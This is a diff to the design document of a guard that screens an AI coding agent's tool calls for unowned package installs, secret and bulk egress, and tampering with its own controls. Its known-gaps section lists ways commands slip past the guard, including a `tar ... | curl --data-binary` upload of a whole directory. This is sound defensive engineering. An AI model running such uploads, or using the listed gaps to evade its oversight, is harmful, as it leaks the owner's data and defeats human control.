@@ -78,7 +78,10 @@ already known are in [Known gaps](#known-gaps).
 - **FR-15, unowned install:** A download that the same command runs is denied or
   asked about. A package install whose name did not come from the owner or the
   project is looked up on npm or PyPI, and asked about if it comes from another
-  package manager, a URL or a repository. For installs, `d5_mode` decides whether the
+  package manager, a URL or a repository. In a git repository, a manifest vouches only for
+  what the last commit has: a package it gained since is checked like one that the command
+  names, until it is installed or committed
+  ([ADR-0034](adr/0034-a-manifest-vouches-for-what-is-committed.md)). For installs, `d5_mode` decides whether the
   result is enforced ([ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md)).
 - **FR-16, off-project reach:** A read of a cloud metadata service asks. So
   does a `curl` or `wget` upload to object storage, a paste site, a bare public
@@ -151,7 +154,8 @@ harness ◄── deny or ask ─── adapter ◄─ Verdict ──┘
 - **Hook:** the entry point. The harness starts a new process for each call
   ([ADR-0006](adr/0006-one-process-per-call.md)). Every wait in it, for the
   network or for `git`, ends early enough to leave half a second to log and
-  print the answer, and a wait cut short asks. If it is still running at its
+  print the answer, and a wait cut short asks, except for `git`
+  ([ADR-0034](adr/0034-a-manifest-vouches-for-what-is-committed.md)). If it is still running at its
   time limit, `hook_timeout_ms`, it exits without a verdict and the harness
   decides.
 - **CLI:** the owner's commands. The hook and the CLI are the same binary.
@@ -185,7 +189,7 @@ first and the model call comes last.
 | Arg bound | Question a call too large to scan or parse | ask | [0018](adr/0018-an-argument-too-large-to-scan-asks.md), [0020](adr/0020-a-shell-command-too-large-to-parse-asks.md) |
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
 | D2, self-write | Protect the control surface, and the guard from tampering | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md), [0031](adr/0031-the-guard-reads-a-repositorys-remotes-from-its-config-file.md) |
-| D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md) |
+| D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md), [0034](adr/0034-a-manifest-vouches-for-what-is-committed.md) |
 | D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-harness-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
 | D4, bulk egress | Question a large send to an unknown host | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
 | D6a, off-project reach | Question a cloud metadata read or an upload | ask | [0015](adr/0015-d6a-metadata-asks-until-counted.md) |
@@ -223,14 +227,17 @@ Each limit is a key in `config.json`, unless the table says otherwise.
 | `intent_char_cap`: length of each of those messages | 2,000 characters | The message is cut |
 | `judge.timeout_ms`: wait for the judge, never over 10 s | 5 s | The judge asks |
 | `d5_registry_timeout_ms`: wait for a registry | 1.5 s | D5 asks |
-| All of D5's registry lookups for one call (fixed) | 2 s | D5 asks |
+| All of D5's registry lookups for one call, and its wait for `git` (fixed) | 2 s | D5 asks. Without `git`'s answer, the manifests vouch for all they have |
 | The repository's config file, read for the project's remotes (fixed) | 1 MB | The project's remotes are not known hosts |
 | Registry response size (fixed) | 5 MB | D5 asks |
 | Packages of one command that D5 checks (fixed) | 100 | D5 asks |
+| Directories of one command, and manifests, that D5 compares with the last commit (fixed) | 20 and 200 | D5 misses what the others gained |
+| Requirements files that one command names (fixed) | 200 | D5 asks |
+| A manifest that D5 compares, and all of a repository's that the last commit has (fixed) | 2 MB and 16 MB | D5 misses what they gained |
 | `d5_registry_cache_ttl_days`: how long D5 trusts "this package exists" | 7 days | D5 looks it up again |
 | `d5_negative_cache_ttl_days`: how long D5 trusts "no such package" | 1 day | D5 looks it up again |
 | `d5_fresh_days`: age under which a package is new | 90 days | The package is not new |
-| `hook_timeout_ms`: the whole hook, never under 1 s plus the online steps that are on (D5's 2 s, then `judge.timeout_ms`), and never over 14 s, under the harness's 15 s. `guard status` shows the limit in force. | 8 s | Each wait stops 0.5 s before the limit and asks. Past the limit, the hook gives no verdict and the harness decides. |
+| `hook_timeout_ms`: the whole hook, never under 1 s plus the online steps that are on (D5's 2 s, then `judge.timeout_ms`), and never over 14 s, under the harness's 15 s. `guard status` shows the limit in force. | 8 s | Each wait stops 0.5 s before the limit and asks, except the one for `git`. Past the limit, the hook gives no verdict and the harness decides. |
 
 ## Known gaps
 
@@ -290,6 +297,7 @@ Where the guard falls short of a requirement.
   `tar czf - . | curl --data-binary @- <url>`, so the guard does not ask.
 - **FR-14:** some slow commands outlast the hook's time limit, and the harness
   then decides without the guard.
+- **FR-15:** a package that a manifest gained is not noticed in the cases that [ADR-0034](adr/0034-a-manifest-vouches-for-what-is-committed.md) lists.
 - **FR-15:** the guard notices that a download is run only in the forms
   [ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md) lists. It misses one that is
   renamed, unpacked or kept in a variable first, as in
